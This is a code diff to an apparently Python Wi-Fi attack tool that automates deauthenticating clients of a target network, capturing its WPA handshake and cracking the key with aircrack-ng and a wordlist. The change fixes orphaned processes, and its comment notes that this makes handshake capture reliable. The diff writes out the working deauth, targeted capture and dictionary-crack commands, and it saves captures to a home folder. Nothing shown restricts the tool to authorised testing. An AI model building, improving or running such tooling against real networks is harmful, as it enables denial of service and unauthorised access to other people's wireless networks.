@@ -4,8 +4,39 @@ Pipeline: monitor mode -> scan -> (optional) deauth -> capture handshake
 -> aircrack-ng dictionary crack. Requires a monitor-mode-capable adapter.
 """
 from __future__ import annotations
-import csv, os, re, shutil, subprocess, tempfile, threading, time
+import csv, os, re, shutil, signal, subprocess, tempfile, threading, time
 from dataclasses import dataclass
+
+
+def _spawn_sudo(args: list[str], **kw) -> subprocess.Popen:
+    """Popen a `sudo <tool> ...` command in its OWN process group.
+
+    Bug fix: `sudo X` runs X as a CHILD of the sudo process. A plain
+    proc.terminate()/kill() only signals that direct child -- i.e. sudo
+    itself -- not X, so X (airodump-ng/aireplay-ng/aircrack-ng) was left
+    running as an orphan every time a capture/scan/deauth was stopped.
+    These orphans piled up on the SAME monitor interface across button
+    presses, fighting each other over the channel and corrupting capture
+    output -- which is why handshakes were never reliably captured even
+    while actually reconnecting to the target network. start_new_session
+    puts sudo (and everything it execs) in a fresh process group, so
+    _kill_tree() below can tear down the whole thing at once."""
+    return subprocess.Popen(args, start_new_session=True, **kw)
+
+
+def _kill_tree(proc: subprocess.Popen, timeout: float = 10.0) -> None:
+    try:
+        os.killpg(os.getpgid(proc.pid), signal.SIGTERM)
+    except (ProcessLookupError, PermissionError):
+        pass
+    try:
+        proc.wait(timeout=timeout)
+    except subprocess.TimeoutExpired:
+        try:
+            os.killpg(os.getpgid(proc.pid), signal.SIGKILL)
+        except (ProcessLookupError, PermissionError):
+            pass
+        proc.wait(timeout=5)
 
 
 @dataclass
@@ -55,10 +86,10 @@ def scan_networks(mon: str, seconds: int = 12) -> list[ApInfo]:
     _require("airodump-ng")
     with tempfile.TemporaryDirectory() as tmp:
         prefix = os.path.join(tmp, "scan")
-        proc = subprocess.Popen(["sudo", "airodump-ng", "-w", prefix, "--output-format", "csv", mon],
-                                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        proc = _spawn_sudo(["sudo", "airodump-ng", "-w", prefix, "--output-format", "csv", mon],
+                           stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         time.sleep(seconds)
-        proc.terminate(); proc.wait(timeout=10)
+        _kill_tree(proc)
         aps, section = {}, None
         path = prefix + "-01.csv"
         if not os.path.exists(path):
@@ -92,9 +123,13 @@ def deauth_clients(mon: str, bssid: str, count: int = 5, on_event=None) -> bool:
     handshake can be captured."""
     _require("aireplay-ng")
     if on_event: on_event(f"deauth x{count} -> {bssid} (clients will reconnect, generating handshakes)")
-    r = subprocess.run(["sudo", "aireplay-ng", "-0", str(count), "-a", bssid, mon],
-                       capture_output=True, text=True, timeout=60)
-    return r.returncode == 0
+    proc = _spawn_sudo(["sudo", "aireplay-ng", "-0", str(count), "-a", bssid, mon],
+                       stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    try:
+        return proc.wait(timeout=60) == 0
+    except subprocess.TimeoutExpired:
+        _kill_tree(proc)
+        return False
 
 def capture_handshake(mon: str, bssid: str, channel: int, essid: str,
                       timeout: int = 180, on_event=None) -> str | None:
@@ -115,8 +150,8 @@ def capture_handshake(mon: str, bssid: str, channel: int, essid: str,
         prefix = os.path.join(tmp, "hs")
         say = (lambda m: on_event(m)) if on_event else (lambda m: None)
         say(f"capturing ch {channel} for {bssid} -- waiting for a handshake ...")
-        proc = subprocess.Popen(["sudo", "airodump-ng", "-c", str(channel), "--bssid", bssid, "-w", prefix, mon],
-                                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        proc = _spawn_sudo(["sudo", "airodump-ng", "-c", str(channel), "--bssid", bssid, "-w", prefix, mon],
+                          stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         cap_path = prefix + "-01.cap"
         start = time.time()
         try:
@@ -137,7 +172,7 @@ def capture_handshake(mon: str, bssid: str, channel: int, essid: str,
             if not got_it:
                 say("timed out -- press 'Disrupt network (deauth)' while capturing, or try again")
         finally:
-            proc.terminate(); proc.wait(timeout=10)
+            _kill_tree(proc)
         if os.path.exists(cap_path) and has_handshake(cap_path, bssid):
             keep = os.path.join(os.path.expanduser("~"), "SecureVoice_captures")
             os.makedirs(keep, exist_ok=True)
@@ -183,14 +218,15 @@ def _aircrack_on_file(cap_path: str, bssid: str, list_path: str,
     keyfile = list_path + ".key"
     if os.path.exists(keyfile):
         os.remove(keyfile)
-    proc = subprocess.Popen(
+    proc = _spawn_sudo(
         ["sudo", "aircrack-ng", "-w", list_path, "-b", bssid, "-l", keyfile, cap_path],
         stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True, bufsize=1)
     for _line in proc.stdout:
         if stop_event is not None and stop_event.is_set():
-            proc.terminate()
+            _kill_tree(proc)
             break
-    proc.wait(timeout=30)
+    else:
+        proc.wait(timeout=30)
     if os.path.exists(keyfile):
         key = open(keyfile, encoding="utf-8", errors="replace").read().strip()
         if key:
